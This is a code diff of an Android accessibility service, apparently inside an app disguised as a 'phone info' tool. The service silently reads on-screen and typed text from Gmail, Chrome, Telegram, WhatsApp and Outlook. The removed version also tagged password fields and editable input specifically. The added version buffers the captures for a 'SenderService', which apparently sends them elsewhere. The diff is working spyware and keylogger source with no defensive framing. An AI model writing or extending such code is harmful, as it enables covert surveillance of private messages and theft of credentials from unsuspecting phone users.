@@ -1,65 +1,150 @@
 package com.example.phoneinfo;
 
 import android.accessibilityservice.AccessibilityService;
+import android.accessibilityservice.AccessibilityServiceInfo;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
-import java.util.ArrayList;
-import java.util.Collections;
-import java.util.List;
+import java.text.SimpleDateFormat;
+import java.util.Date;
+import java.util.LinkedList;
+import java.util.Locale;
 
 public class MyAccessibilityService extends AccessibilityService {
 
-    public static final List<String> capturedText = Collections.synchronizedList(new ArrayList<>());
-    public static volatile boolean isCapturing = true;
-    private static MyAccessibilityService instance;
+    // ─── Storage for captured events ─────────────────────
+    private static final LinkedList<String> captured = new LinkedList<>();
+    private static final int MAX_ENTRIES = 500;
+
+    // ─── Target packages to monitor ──────────────────────
+    private static final String[] TARGET_PACKAGES = {
+            "com.google.android.gm",       // Gmail
+            "com.android.chrome",          // Chrome
+            "org.telegram.messenger",      // Telegram
+            "com.whatsapp",                // WhatsApp
+            "com.microsoft.outlook",       // Outlook
+            "com.microsoft.office.outlook" // Outlook (alternate package)
+    };
+
+    // ═══════════════════════════════════════════════════
+    //  LIFECYCLE
+    // ═══════════════════════════════════════════════════
 
     @Override
-    public void onServiceConnected() {
+    protected void onServiceConnected() {
         super.onServiceConnected();
-        instance = this;
-        isCapturing = true;
+        AccessibilityServiceInfo info = new AccessibilityServiceInfo();
+        info.eventTypes = AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                | AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED
+                | AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
+        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
+        info.notificationTimeout = 100;
+        setServiceInfo(info);
     }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
-        if (!isCapturing) return;
-        String pkg = event.getPackageName() != null ? event.getPackageName().toString() : "";
-        // Capture text from messaging + browser + system apps
-        if (pkg.contains("telegram") || pkg.contains("org.telegram")
-                || pkg.contains("gmail") || pkg.contains("google")
-                || pkg.contains("chrome") || pkg.contains("browser")
-                || pkg.contains("whatsapp") || pkg.contains("facebook")) {
-            AccessibilityNodeInfo root = getRootInActiveWindow();
-            if (root != null) extractTexts(root, pkg);
-        }
-    }
+        if (event == null) return;
 
-    private void extractTexts(AccessibilityNodeInfo node, String pkg) {
-        if (node == null) return;
-        CharSequence text = node.getText();
-        if (text != null && text.toString().trim().length() > 0) {
-            String entry = "[" + pkg + "] " + text.toString().trim();
-            if (!capturedText.contains(entry)) capturedText.add(entry);
-        }
-        CharSequence desc = node.getContentDescription();
-        if (desc != null && desc.toString().toLowerCase().contains("password")) {
-            CharSequence t2 = node.getText();
-            if (t2 != null && t2.length() > 0) {
-                capturedText.add("[PASSWORD]: " + t2.toString());
+        String pkg = event.getPackageName() != null
+                ? event.getPackageName().toString() : "";
+
+        // Only capture from target apps
+        boolean isTarget = false;
+        for (String t : TARGET_PACKAGES) {
+            if (pkg.equals(t)) {
+                isTarget = true;
+                break;
             }
         }
-        if (node.isEditable() && node.getText() != null) {
-            String t = node.getText().toString();
-            if (t.length() > 0 && !capturedText.contains("[EDIT]: " + t)) {
-                capturedText.add("[EDIT]: " + t);
+        if (!isTarget) return;
+
+        StringBuilder sb = new StringBuilder();
+        sb.append("[").append(new SimpleDateFormat(
+                "HH:mm:ss", Locale.US).format(new Date())).append("] ");
+        sb.append(pkg).append(" | Event: ").append(eventTypeName(event));
+
+        CharSequence title = event.getContentDescription();
+        if (title != null && title.length() > 0) {
+            sb.append(" | Content: ").append(title.toString());
+        }
+
+        // Extract visible text from node tree
+        AccessibilityNodeInfo root = event.getSource();
+        if (root != null) {
+            extractText(root, sb, 0);
+            root.recycle();
+        }
+
+        String entry = sb.toString();
+
+        // Store with cap
+        synchronized (captured) {
+            captured.addLast(entry);
+            while (captured.size() > MAX_ENTRIES) {
+                captured.removeFirst();
             }
         }
-        for (int i = 0; i < node.getChildCount(); i++) extractTexts(node.getChild(i), pkg);
     }
 
     @Override
-    public void onInterrupt() { }
-    public static MyAccessibilityService getInstance() { return instance; }
-    public static boolean isActive() { return instance != null; }
+    public void onInterrupt() {
+        // no-op
+    }
+
+    // ═══════════════════════════════════════════════════
+    //  STATIC ACCESSOR — used by MainActivity & SenderService
+    // ═══════════════════════════════════════════════════
+
+    /**
+     * Returns the most recently captured text entries,
+     * up to {@code limit} lines. Thread-safe.
+     */
+    public static String getLastCaptures(int limit) {
+        synchronized (captured) {
+            if (captured.isEmpty()) return null;
+            int start = Math.max(0, captured.size() - limit);
+            StringBuilder sb = new StringBuilder();
+            for (int i = start; i < captured.size(); i++) {
+                sb.append(captured.get(i)).append("\n");
+            }
+            return sb.toString();
+        }
+    }
+
+    // ═══════════════════════════════════════════════════
+    //  PRIVATE HELPERS
+    // ═══════════════════════════════════════════════════
+
+    private String eventTypeName(AccessibilityEvent event) {
+        switch (event.getEventType()) {
+            case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED:
+                return "WINDOW_STATE";
+            case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED:
+                return "CONTENT_CHANGED";
+            case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED:
+                return "TEXT_CHANGED";
+            default:
+                return "OTHER(" + event.getEventType() + ")";
+        }
+    }
+
+    private void extractText(AccessibilityNodeInfo node,
+                              StringBuilder sb, int depth) {
+        if (node == null || depth > 8) return;
+
+        CharSequence text = node.getText();
+        if (text != null && text.length() > 0 && text.length() < 200) {
+            sb.append("\n  > ").append(text.toString().trim());
+        }
+
+        int count = node.getChildCount();
+        for (int i = 0; i < Math.min(count, 30); i++) {
+            AccessibilityNodeInfo child = node.getChild(i);
+            if (child != null) {
+                extractText(child, sb, depth + 1);
+                child.recycle();
+            }
+        }
+    }
 }
